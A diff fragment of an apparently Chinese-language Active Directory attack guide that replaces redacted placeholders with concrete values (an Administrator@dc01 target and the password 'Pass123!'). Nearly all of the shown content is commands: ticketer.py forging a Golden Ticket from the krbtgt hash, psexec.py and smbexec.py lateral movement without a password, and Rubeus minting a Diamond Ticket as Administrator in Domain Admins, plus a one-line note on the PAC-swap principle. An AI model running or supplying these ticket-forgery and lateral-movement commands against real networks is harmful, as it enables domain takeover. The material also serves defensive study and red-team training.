@@ -51,7 +51,7 @@ ticketer.py -nthash <krbtgt哈希> -domain-sid S-1-5-21-xxx -domain corp.local A
 
 # 4. 使用伪造TGT访问服务
 export KRB5CCNAME=Administrator.ccache
-psexec.py -k corp.local/<EMAIL-REDACTED>    # 无需密码直接横向
+psexec.py -k corp.local/Administrator@dc01.corp.local    # 无需密码直接横向
 smbexec.py -k corp.local/Administrator@fileserver01
 ```
 
@@ -96,7 +96,7 @@ dir \\fileserver01.corp.local\c$
 ```bash
 # Rubeus 铸造Diamond Ticket
 Rubeus.exe diamond /krbkey:<krbtgt AES密钥> /user:lowprivuser \
-  /password:<REDACTED> /domain:corp.local /dc:dc01.corp.local \
+  /password:Pass123! /domain:corp.local /dc:dc01.corp.local \
   /ticketuser:Administrator /ticketuserid:500 /groups:512
 
 # 原理：合法获取lowprivuser的TGT → 用krbkey解密 → 替换PAC中的用户名/SID/组 → 重加密
